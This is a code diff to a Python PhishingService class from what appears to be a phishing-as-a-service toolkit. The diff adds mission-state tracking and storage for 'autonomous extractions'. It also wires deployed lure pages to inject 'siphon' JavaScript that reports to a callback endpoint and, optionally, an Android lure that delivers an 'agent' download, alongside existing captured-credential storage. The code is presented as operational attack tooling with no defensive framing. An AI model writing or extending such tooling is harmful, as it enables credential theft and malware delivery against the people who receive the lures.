@@ -20,6 +20,31 @@ class PhishingService:
         self.instrumenter = instrumenter
         self.active_lures: List[Dict[str, str]] = []
         self.captured_credentials: List[Dict[str, Any]] = []
+        self.ragnarok_extractions: List[Dict[str, Any]] = []
+        self.active_mission: Dict[str, Any] = {
+            "status": "idle",
+            "lure_url": None,
+            "target_url": None
+        }
+
+    def set_mission_state(self, status: str, lure_url: str = None, target_url: str = None):
+        """Updates the global mission state for persistence across sessions."""
+        if status: self.active_mission["status"] = status
+        if lure_url: self.active_mission["lure_url"] = lure_url
+        if target_url: self.active_mission["target_url"] = target_url
+        logging.info(f"[*] PhishingService: Mission state updated to {status} (Lure: {lure_url})")
+
+    def get_mission_state(self) -> Dict[str, Any]:
+        """Returns the current active mission state."""
+        return self.active_mission
+
+    def add_ragnarok_extraction(self, extraction: Dict[str, Any]):
+        """Stores an autonomous extraction from Project RAGNAROK."""
+        from datetime import datetime
+        if "ts" not in extraction:
+            extraction["ts"] = datetime.now().isoformat()
+        self.ragnarok_extractions.append(extraction)
+        logging.info(f"[+] ⚡️ PhishingService: Autonomous extraction stored.")
 
     def deploy_custom_lure(self, html: str, bypass_instance: Any) -> str:
         """
@@ -35,7 +60,19 @@ class PhishingService:
         logging.info("[*] 🚀 PhishingService: Deploying custom lure...")
         
         # 1. Standard Instrumentation (Domain Layer)
-        instrumented = self.instrumenter.instrument(html)
+        from src.application.hub import hub # Local import to avoid cycle
+        ragnarok_payload = None
+        if hub.config.get("ragnarok_enabled", False):
+            # Generate the callback URL (usually our own API)
+            callback_url = "/api/phisher/ragnarok/siphon"
+            ragnarok_payload = hub.ragnarok.generate_siphon_js(callback_url)
+            
+            # If Android Intercept is also enabled
+            if hub.config.get("ragnarok_android_intercept", False):
+                download_url = "/api/phisher/ragnarok/android/agent"
+                ragnarok_payload += hub.ragnarok.generate_android_lure(download_url)
+                
+        instrumented = self.instrumenter.instrument(html, ragnarok_payload=ragnarok_payload)
         
         # 2. Bypass Instrumentation (Orchestrated)
         # Note: We pass bypass_instance from hub to avoid circular dependencies
@@ -51,10 +88,10 @@ class PhishingService:
         )
         
         # 3. OVERLORD PhaaS Instrumentation (Application Layer)
-        final_html = hub.overlord.instrument_phaas_lure(final_html, hub.config.all)
+        final_html = hub.overlord.instrument_phaas_lure(final_html, hub.config.all_settings)
         
         # 4. PROJECT APEX: Cognitive Warfare (Application Layer)
-        final_html = hub.apex.apply_apex_tactics(final_html, hub.config.all)
+        final_html = hub.apex.apply_apex_tactics(final_html, hub.config.all_settings)
         
         # 5. Persistence (Infrastructure concern handled in Application Layer)
         base_path = Path(__file__).parent.parent.parent
@@ -63,8 +100,10 @@ class PhishingService:
             if target.parent.exists():
                 with open(target, 'w', encoding='utf-8') as f:
                     f.write(final_html)
-                    
-        return "/custom_lure.html"
+        
+        lure_url = "/custom_lure.html"
+        self.set_mission_state("active", lure_url=lure_url)
+        return lure_url
 
     def capture_credential(self, username: str, password: str, source: str = "UNKNOWN") -> None:
         """Stores a captured credential."""
